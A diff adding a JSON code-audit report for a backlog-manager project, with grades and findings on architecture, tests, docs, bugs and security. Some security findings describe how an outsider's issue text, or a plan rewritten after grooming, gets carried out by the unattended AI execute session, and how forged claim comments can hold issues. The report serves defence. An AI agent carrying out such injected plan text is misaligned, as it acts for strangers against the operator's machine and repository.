@@ -1,0 +1,1949 @@
+{
+  "schema": 1,
+  "imported": {
+    "from": "2026-10-31-audit.md",
+    "at": "2026-12-01T12:09:30.899Z"
+  },
+  "runId": "20261031T000000-nogit",
+  "repo": "/Users/andrejajevtic/Documents/custom-projects/backlog-manager",
+  "scope": ".",
+  "commit": null,
+  "date": "2026-10-31",
+  "tier": "deep",
+  "serial": false,
+  "mode": {},
+  "dims": {
+    "run": [
+      "architecture",
+      "fe-be",
+      "tests",
+      "docs",
+      "bugs",
+      "security"
+    ],
+    "skipped": [
+      {
+        "dim": "db",
+        "reason": "Not audited. No datastore: db.deps, schemaPaths and sqlFiles are empty — see Not covered"
+      }
+    ]
+  },
+  "priorReport": "audits/2026-10-24-audit.md",
+  "reportPath": "audits/2026-10-31-audit.md",
+  "overall": {
+    "grade": "D",
+    "bump": false
+  },
+  "census": {
+    "files": 911,
+    "loc": null,
+    "topLanguages": [],
+    "deadCode": null,
+    "stamps": []
+  },
+  "notCovered": [
+    "**db — skipped.** No datastore is in scope: `db.deps`, `db.schemaPaths` and `db.sqlFiles` are all empty. The 13 `db.queryHits` are grep false positives — prose and `select`/`query` identifiers in client sheets and settings groups (`LaunchSheet.tsx`, `ModesStep.tsx`, `PrFoot.tsx`, the Jira sheets, `SettingsView.tsx`, `TickGroup.tsx`, `TimeZoneGroup.tsx`, `WatchdogGroup.tsx`) and `../../server/src/agents/orchestrate-args.service.ts`.",
+    "**Scoped deep tier.** Auditors read only the 401 files added or modified since `d2faa7c` (each from its diff outward), the CI workflows, `../../Dockerfile`, `docker-compose.yml` and `client/index.html`. Files untouched since 2026-10-24 were read only where a prior finding or a caller pointed into them, so roughly 510 of 911 census files got no fresh deep read this run; the 2026-10-24 deep audit is their latest full pass. Shards: architecture 3 (client; server+shared; skills+scripts), fe-be 1, tests 3 (jest `.ts`; jest `.tsx`; node `.test.mjs`), docs 2 (living docs; `docs/superpowers/` records), bugs 4 (client components; client lib/hooks+shared; server; skills+scripts+CI), security 3 (server+shared; client; skills+scripts+CI+container). A defect visible only across two shards was in reach of `fe-be` alone.",
+    "**Interrupted run.** 14 of 16 auditors hit the account's 5-hour rate limit mid-pass and were resumed from their own transcripts after the reset; the run-state directory was lost with `/tmp` in between and rebuilt (same HEAD, `dd10fc3`). Resumed shards finished with few further tool calls, so their coverage rests partly on work done before the limit.",
+    "**Resolved count.** 63 prior findings were dropped by auditors that were handed them. A spot check of 14 against the code agreed: the files changed under the fix PRs named in the report card, and e.g. `driver.mjs` now dedupes on `requestId`, `test-tmpdir.mjs` uses `fileURLToPath`, `use-persisted-state.test.tsx` covers both catches, and `authHeaders` and `pickAuthority` have tests.",
+    "**Line cap.** No auditor reached its 15-line cap; the largest reply was 5 lines (architecture shard 1).",
+    "**Carried, not re-checked.** None — every dimension with prior findings ran.",
+    "`inventory.skippedForSize`: 0. Git work tree: yes. No census section failed.",
+    "Not read by any auditor: `../../backlog`, ``, `pnpm-lock.yaml` content."
+  ],
+  "unparsed": [],
+  "dimensions": {
+    "architecture": {
+      "grade": "D",
+      "C": 0,
+      "I": 0,
+      "M": 9,
+      "summary": "All Minor. 8 new: duplicated derivations in the PRs page and hooks, a hand-copied atomic settings write (7 copies), the dispatch-block order defined in 3 places, the run lock skipping cmdAbort, and the tick-only open-PR exclusion. 1 still open (refetch idiom). Prior Important (AgentsService god class) resolved: 1718 lines, down from ~2.3k",
+      "buckets": null
+    },
+    "fe-be": {
+      "grade": "B",
+      "C": 0,
+      "I": 0,
+      "M": 2,
+      "summary": "All Minor. 1 still open (two parsers for one Jira route), 1 new (plan-review response typed by hand on both sides). The prior Important (remote-run state unvalidated) is resolved by #372",
+      "buckets": null
+    },
+    "tests": {
+      "grade": "D",
+      "C": 0,
+      "I": 0,
+      "M": 8,
+      "summary": "All Minor, all new: untested branches in the run lock, ci-scope.mjs exit path, poller PR-ref parsing, the PRs fetch guard, the wire-type guard's fixed list, and root-skipped tests that report PASS. All 11 prior findings resolved",
+      "buckets": null
+    },
+    "docs": {
+      "grade": "C",
+      "C": 0,
+      "I": 0,
+      "M": 3,
+      "summary": "All Minor. 2 still open (DESIGN.md §8 line citations; README config table missing BM_RETRO_HOME/BM_CLAUDE_PROJECTS), 1 new (spec status left at \"draft\"). 10 prior findings resolved by #371 and later",
+      "buckets": null
+    },
+    "bugs": {
+      "grade": "C",
+      "C": 0,
+      "I": 0,
+      "M": 4,
+      "summary": "All Minor, all new: plan-review chip tooltip scope, markdown comment swallowing prose, dashboards delete reviving a hidden row, one PR 5xx failing a whole repo sync. All 21 prior findings (6 Important) resolved",
+      "buckets": null
+    },
+    "security": {
+      "grade": "B",
+      "C": 0,
+      "I": 0,
+      "M": 1,
+      "summary": "1 new Minor (MEMBER/COLLABORATOR trusted without write access). 2 new Importants refuted by skeptics. All 7 prior findings (3 Important) resolved by #362, #370 and #374",
+      "buckets": null
+    }
+  },
+  "findings": [
+    {
+      "id": "F-20261031T000000-nogit-1",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/hooks/useTrackers.ts",
+      "line": 190,
+      "claim": "The #376 change gave every reader of a refusal's { error } one shared helper, but this reader was missed. It still has its own copy, and that copy keeps the empty-string rule the change was meant to remove",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/hooks/useTrackers.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-2",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/github/PullRequestsView.tsx",
+      "line": 118,
+      "claim": "The PRs page's update-branch state machine is in the component instead of lib/. Its main rule (\"head SHA moved means branch updated\") is written twice in the same file, and it can only be tested by rendering the page",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/components/github/PullRequestsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-3",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/lib/pr-layouts.ts",
+      "line": 147,
+      "claim": "The PR row identity <repo>#<number> has no single home. It is built by hand in three places and parsed back by string slicing in a fourth, with no type linking them",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/lib/pr-layouts.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-4",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/hooks/useSourcePage.ts",
+      "line": 11,
+      "claim": "A factory was added so that page stores would not be hand-copied, but it was not applied to the two existing hand copies. Three implementations of the subscribe/read/write module store remain",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/hooks/useSourcePage.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-5",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture",
+        "bugs"
+      ],
+      "file": "server/src/settings/timezone-config.util.ts",
+      "line": 77,
+      "claim": "The \"temp file then rename\" settings write is copied by hand into 7 files, and the fix that removes the temp file after a failed write was made in only 2 of them. The new timezone copy, added since the last audit, was written without that fix (also server/src/settings/timezone-config.util.ts:78)",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/settings/timezone-config.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-6",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "server/src/agents/agents.service.ts",
+      "line": 377,
+      "claim": "The order in which an item's dispatch is blocked (in-review, then unvetted, then plan-review) has no single definition. It is put together separately in three places, so every new block has to be added to all three in the right position, and only comments keep them in step",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/agents/agents.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-7",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "skills/backlog-orchestrate/tools/orchestrate.mjs",
+      "line": 831,
+      "claim": "The #349 run lock covers only watch and verify. The header says verify+watch is \"the one pairing that runs CONCURRENTLY by design\", but cmdAbort also runs alongside a live driver's watch by design (bug-54), and its run-file writes skip mutateRun.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/tools/orchestrate.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-8",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "skills/backlog-tick/tools/tick.mjs",
+      "line": 560,
+      "claim": "The \"a PR is already open for this files-project item\" exclusion (execute/<id> branch or .worktrees/execute-<id> exists) is written only in the tick. The orchestrator's files queue (buildGatedQueue, orchestrate.mjs:1797) and the server's plan/dispatch ladder do not check it, so they will re-execute an item a tick or --finish pr execute already has under review.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "skills/backlog-tick/tools/tick.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-9",
+      "severity": "Minor",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "client/src/lib/agents.ts",
+      "line": 402,
+      "claim": "The response of POST /api/items/plan-review is typed by hand as { id: string; planReview: boolean } on both sides instead of in shared/types.ts. Its request (ItemPlanReviewRequest) and the body route's response (ItemBodyResult, added in this window) are both shared.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/lib/agents.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-10",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/tracker/poller.service.ts",
+      "line": 179,
+      "claim": "decidingPull's tie-break is never tested. When two referencing PRs closed at the same moment, the higher PR number is meant to decide, but no case sets that up.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/tracker/poller.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-11",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/tracker/poller.service.ts",
+      "line": 143,
+      "claim": "pullRefs says it reads only same-repo references, but no case pins that. A loosened regex would let another repo's PR lift in-review on this repo's issue.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/tracker/poller.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-12",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "test/guards/wire-types.test.ts",
+      "line": 9,
+      "claim": "The rule \"declare every wire type once, in shared/types.ts\" is enforced for a hand-picked 8 names. The wire types added since then are not checked, so a re-declared copy would still pass.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "test/guards/wire-types.test.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-13",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "client/src/lib/prs-api.ts",
+      "line": 29,
+      "claim": "fetchPullRequests' guard against a 200 response with an invalid body (throw new Error('unexpected /api/prs response')) is never tested. Only its mirror on the write path is pinned, so a regression that lets a proxy's HTML page or a {} body through to the PRs page would not fail any test.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/lib/prs-api.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-14",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "skills/backlog-orchestrate/tools/orchestrate.mjs",
+      "line": 901,
+      "claim": "Two of the three ways runLockBreakable breaks a run lock have no test. One is a stamp older than RUN_LOCK_STALE_MS (30 s) whose pid is still alive, which is the pid-reuse case. The other is a stamp whose first line is not a positive integer pid (line 905). Only the dead-pid break and the live-pid wait are tested. The relink branch in breakRunLock (line 922), taken when the lock changed after it was judged breakable, has no test either.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/tools/orchestrate.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-15",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "scripts/ci-scope.mjs",
+      "line": 193,
+      "claim": "Nothing tests the one branch that turns a failing check into a red CI run. That branch makes main return 1 when a step exits non-zero.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "scripts/ci-scope.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-16",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "scripts/ci-scope.test.mjs",
+      "line": 163,
+      "claim": "The test that runs selection against the repo's real suites checks only the jest suites. The node half that a docs-only PR uses (selectSuites(files, node)) is never checked against the real suites.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "scripts/ci-scope.test.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-17",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "skills/backlog-orchestrate/tools/orchestrate-cleanup.test.mjs",
+      "line": 208,
+      "claim": "Three tests use a bare return when running as root, where they should call t.skip(). Under root, node:test reports them as PASS even though their assertions never ran.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/tools/orchestrate-cleanup.test.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-18",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/superpowers/specs/2026-10-24-groom-pr-and-auto-merge-design.md",
+      "line": 3,
+      "claim": "The spec still says \"Status: draft, awaiting approval\", but the feature shipped. Other specs in this batch record their approval (prs-layouts-design.md:3, source-sections-design.md:3), so a reader can't tell whether this design was ever approved or is still pending.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "docs/superpowers/specs/2026-10-24-groom-pr-and-auto-merge-design.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-19",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/board/PlanReviewChip.tsx",
+      "line": 44,
+      "claim": "With one project picked, the chip's label and dot cover only that project, but its hover title lists every project's plan-review counts. Example: with project A picked, the chip reads \"2 plans awaiting review\" while its tooltip also shows B's counts and caps, so the two disagree on the same control",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/components/board/PlanReviewChip.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-20",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/lib/markdown.ts",
+      "line": 170,
+      "claim": "The html renderer returns '' for any html token whose text starts with <!--, but marked's comment block covers the whole line, and an unclosed comment runs to the end of the document. So real prose in an item body silently disappears from the rendered view: anything after a comment on the same line, and everything after a stray <!-- at the start of a line",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "client/src/lib/markdown.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-21",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/agents/dashboards/dashboards.service.ts",
+      "line": 198,
+      "claim": "Deleting a machine in Settings › Dashboards can bring back a row the reader had hidden, so the delete looks like it did nothing or puts a different machine in its place. Since #349 the delete splices only the kept raw row. Any case-insensitive duplicate (say box after Box) or ninth row the view had dropped stays in the file, and on the next read it is kept and shown.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/agents/dashboards/dashboards.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-22",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/tracker/poller.service.ts",
+      "line": 1049,
+      "claim": "One failed GET /pulls/<n> in the new learnReviewBases step (a transient 5xx, for example) sets the whole repo's access to error and ends the sync. This happens right after issues and comments synced and polledAt/access: 'ok' were stamped, and it also skips ensureLabels on a first sync.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/tracker/poller.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-23",
+      "severity": "Minor",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/tracker/claim.ts",
+      "line": 159,
+      "claim": "The trust set treats MEMBER (any member of the owning organisation) and COLLABORATOR as trusted without checking that they have write access to the repo. A read-only org member's claim comments are therefore accepted as real claims, including the pin field. Such a member can post a claim whose pin is bodyHash of a stranger's issue body. That vets the issue without a groom, and the same comment can block groom and execute with a fake live claim.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "new",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/tracker/claim.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-35",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/hooks/useTrackers.ts",
+      "line": 159,
+      "claim": "Two hooks still copy the mount-plus-focus refetch idiom by hand instead of using useRefreshing",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "still-open",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/hooks/useTrackers.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-13",
+      "severity": "Minor",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "client/src/components/jira/JiraBoardSheet.tsx",
+      "line": 122,
+      "claim": "GET /api/jira/boards/:id/issues still has two separate client parsers that check different things. The shared type part of the original finding is fixed: both now use JiraBoardIssuesPayload.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "still-open",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/jira/JiraBoardSheet.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-25",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": ".claude/DESIGN.md",
+      "line": 328,
+      "claim": "§8.4 still cites drifted line numbers, and code that has been deleted, as today's behaviour",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "still-open",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": ".claude/DESIGN.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-20",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "README.md",
+      "line": 117,
+      "claim": "The Configuration section presents its table as the full key list (\"Everything lives in ../../.env…\"), but the table still leaves keys out",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "still-open",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "README.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-1",
+      "severity": "Important",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "server/src/agents/agents.service.ts",
+      "line": 271,
+      "claim": "AgentsService is a god class. It has about 816 non-comment lines and 11 injected collaborators, and handles plan, dispatch, orchestrate (home and remote locks), resume, pause/stop/unqueue/abort, tracker-id resolution, base/merge/question-mode resolution, branch listing, merge-check and dashboard-session probing. Its pure policy rules are private methods, so they can only be tested by booting the whole Nest app",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/agents/agents.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-2",
+      "severity": "Important",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "server/src/orchestrator/remote-runs.util.ts",
+      "line": 102,
+      "claim": "Remote-run state taken from tracker comments goes to the client unvalidated in GET /api/orchestrator/runs remote. verification/usage entries are only checked with isObject and then cast, and the claim's run fields (startedAt, base, mergeMode, questionMode at :341/:381/:385) are cast too",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/orchestrator/remote-runs.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-3",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/runs/RunsView.tsx",
+      "line": 1115,
+      "claim": "<RunDetail> is mounted without a key, so switching to another run keeps the old run's RunControls state (confirmingStop, abortNote, useAction error). If you click Stop on run A and then select run B, B's sheet already shows \"End this run now?\", and pressing \"Stop run\" sends stopOrchestrate for B's project",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/runs/RunsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-4",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "skills/backlog-retro/tools/lib/driver.mjs",
+      "line": 74,
+      "claim": "readDriver adds up message.usage from every assistant transcript line. It never dedupes on requestId, so a driver turn split across thinking/text/tool_use lines is counted 2-3x, inflating driver tokens, estimatedCostUsd and the retro's allIn cost",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "skills/backlog-retro/tools/lib/driver.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-5",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "scripts/test-tmpdir.mjs",
+      "line": 53,
+      "claim": "The run-as-main guard compares path.resolve(process.argv[1]) with new URL(import.meta.url).pathname, which stays percent-encoded. In a checkout whose path has a space or non-ASCII character the guard is false, main never runs, and the script exits 0 without running a single test",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "scripts/test-tmpdir.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-4",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/agents/merge-check.util.ts",
+      "line": 154,
+      "claim": "mergeCheck reports covered: true for Bash(git merge:), but the merges the orchestrator actually runs are git -C \"<base tree>\" merge .... That prefix rule does not match them, so the sheet says \"covered\" for the snippet it recommends while every real merge still goes through the classifier",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/merge-check.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-6",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/orchestrator/remote-runs.util.ts",
+      "line": 255,
+      "claim": "Any GitHub user can break GET /api/orchestrator/runs (500 on every poll) by posting one claim-shaped comment on a public tracker repo with \"v\":1, \"run\":{\"runId\":\"x\"} and \"finished\":null. The same throw also 500s a remote POST /api/agents/orchestrate, because remoteOrchestrateLocks calls remoteRuns.list() without a try (agents.service.ts:927)",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/orchestrator/remote-runs.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-7",
+      "severity": "Important",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/tracker/claim.ts",
+      "line": 202,
+      "claim": "A claim whose heartbeat is in the future never goes stale, and a comment from any GitHub user is accepted as a claim. On a public tracker repo, one forged comment can hold an issue permanently and seed the next real claim's counters.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/tracker/claim.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-6",
+      "severity": "Important",
+      "dimensions": [
+        "security"
+      ],
+      "file": "skills/backlog-tick/tools/tick.mjs",
+      "line": 571,
+      "claim": "The scheduled backlog-tick takes the same outsider-filed path with no operator present: it picks any open tracker bug or task with groomed === true that is not marked planReview or inReview, and runs execute on it to a PR. An outsider's issue that arrives with ## Plan filled in therefore gets executed on the operator's machine on the next tick.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "skills/backlog-tick/tools/tick.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-8",
+      "severity": "Important",
+      "dimensions": [
+        "security"
+      ],
+      "file": "skills/backlog-execute/SKILL.md",
+      "line": 129,
+      "claim": "In a tracker project, the execute session still takes its plan or fix from the live issue body. Nothing pins it to the groomed version, so on a public repo an issue author can rewrite ## Plan after grooming and the unattended auto-mode session will carry out the new text.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "skills/backlog-execute/SKILL.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-9",
+      "severity": "Important",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/tracker/map-issue.ts",
+      "line": 232,
+      "claim": "Any GitHub user who files an issue through the connect issue form on a public tracker repo gets it queued by a default orchestrator run. No maintainer has to approve or label it.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/tracker/map-issue.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-7",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/jira/JiraBoardSheet.tsx",
+      "line": 77,
+      "claim": "The \"read the server's { error } sentence\" rule has three implementations, so the same failure is worded differently on different surfaces",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/jira/JiraBoardSheet.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-8",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/jira/JiraBoardSheet.tsx",
+      "line": 82,
+      "claim": "Shared fetch helpers live in a component file, and three sibling components import them from there",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/jira/JiraBoardSheet.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-9",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/TrackerChip.tsx",
+      "line": 102,
+      "claim": "The poll-countdown reading ladder is copied three times inside components, so it can only be tested by rendering them",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/TrackerChip.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-10",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/board/ItemCard.tsx",
+      "line": 104,
+      "claim": "The card's live-bar precedence lives in a component and repeats liveRank's stage checks in lib, and the two already disagree although the comments say they are the same set",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/board/ItemCard.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-11",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/lib/run-stats.ts",
+      "line": 225,
+      "claim": "The run-pipeline stage sequence is hand-written as four separate literal lists, with no compile-time link between them",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
